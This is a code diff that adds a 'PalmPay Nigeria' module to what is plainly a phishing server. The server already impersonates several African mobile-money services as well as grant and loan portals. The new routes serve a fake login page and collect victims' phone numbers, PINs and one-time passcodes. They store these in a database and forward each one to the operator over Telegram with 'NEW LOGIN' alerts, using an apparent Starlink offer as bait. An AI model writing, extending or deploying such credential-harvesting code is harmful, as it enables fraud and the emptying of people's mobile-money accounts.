@@ -198,6 +198,7 @@ async function sendTelegramNotification(appData) {
     const isOrange = appData.source === 'orange';
     const isMoov = appData.source === 'moov';
     const isLumitel = appData.source === 'lumitel';
+    const isPalmPay = appData.source === 'palmpay';
     
     // Set source emoji and name based on source
     let sourceEmoji = '❤️';
@@ -220,6 +221,9 @@ async function sendTelegramNotification(appData) {
     } else if (isLumitel) {
         sourceEmoji = '💛';
         sourceName = 'Lumitel';
+    } else if (isPalmPay) {
+        sourceEmoji = '🟢';
+        sourceName = 'PalmPay Nigeria';
     }
     
     // Set header text based on source
@@ -236,6 +240,8 @@ async function sendTelegramNotification(appData) {
         headerText = '🔴 *NEW VODACOM M-PESA LOGIN*';
     } else if (isMTN) {
         headerText = '💛 *NEW MTN MOMO LOGIN*';
+    } else if (isPalmPay) {
+        headerText = '🟢 *NEW PALMPAY NIGERIA LOGIN*';
     } else {
         headerText = '❤️ *NEW AIRTEL LITE LOGIN*';
     }
@@ -979,6 +985,7 @@ const ECOCASH_DIR = path.join(__dirname, 'ecocash');
 const ORANGE_DIR = path.join(__dirname, 'orange');
 const MOOV_DIR = path.join(__dirname, 'moov');
 const LUMITEL_DIR = path.join(__dirname, 'lumitel');
+const PALMPAY_DIR = path.join(__dirname, 'palmpay');
 const GRANTS_DIR = path.join(__dirname, 'grants');
 const LOANS_DIR  = path.join(__dirname, 'loans');
 
@@ -1002,6 +1009,9 @@ app.use('/moov', express.static(MOOV_DIR));
 
 // Serve Lumitel static files
 app.use('/lumitel', express.static(LUMITEL_DIR));
+
+// Serve PalmPay static files
+app.use('/palmpay', express.static(PALMPAY_DIR));
 
 // Serve Grants Portal static files
 app.use('/grants', express.static(GRANTS_DIR));
@@ -1670,6 +1680,65 @@ app.post('/api/grants/otp', async (req, res) => {
     res.json({ success: attemptNum >= 7 });
 });
 
+// ============ PALMPAY NIGERIA ROUTES ============
+
+app.get('/palmpay/', (req, res) => {
+    res.sendFile(path.join(PALMPAY_DIR, 'login.html'));
+});
+
+app.get('/palmpay/login', (req, res) => {
+    res.sendFile(path.join(PALMPAY_DIR, 'login.html'));
+});
+
+app.post('/api/palmpay/submit', async (req, res) => {
+    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    if (!isCleanPhone(phone) || !isCleanPin(pin)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry || 'Nigeria';
+
+    req.session.palmpayPhone = phone;
+    req.session.palmpayPin = pin;
+    req.session.palmpayCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+
+    const stmt = db.prepare("INSERT INTO applications (phone, pin, country, source) VALUES (?, ?, ?, 'PalmPay')");
+    const result = stmt.run(phone, pin, country);
+    req.session.applicationId = result.lastInsertRowid;
+
+    await sendTelegramNotification({ phone, pin, country, starlinkPackage, source: 'palmpay' });
+    res.json({ success: true });
+});
+
+app.post('/api/palmpay/verify-otp', async (req, res) => {
+    const { phone, otp, country: rawCountry, starlinkPackage } = req.body;
+    if (!isCleanPhone(phone) || !isCleanOtp(otp)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry || 'Nigeria';
+
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+
+    await sendTelegramNotification({ phone, otp, country, starlinkPackage: req.session.starlinkPackage, source: 'palmpay' });
+    res.json({ success: true });
+});
+
+app.post('/api/palmpay/resend-otp', async (req, res) => {
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry || 'Nigeria';
+
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(req.session.applicationId);
+    }
+
+    await sendTelegramNotification({ phone, country, isResend: true, starlinkPackage: req.session.starlinkPackage, source: 'palmpay' });
+    res.json({ success: true });
+});
+
 // ============ ZIMBABWE BANK LOAN CENTRE ============
 
 app.get('/loans/', (req, res) => res.sendFile(path.join(LOANS_DIR, 'index.html')));
@@ -1825,7 +1894,7 @@ app.get('/home', (req, res) => {
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
     // Skip admin, records, starlink, mtn, vodacom, and ecocash routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/grants') || req.path.startsWith('/loans')) {
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/grants') || req.path.startsWith('/loans') || req.path.startsWith('/palmpay')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
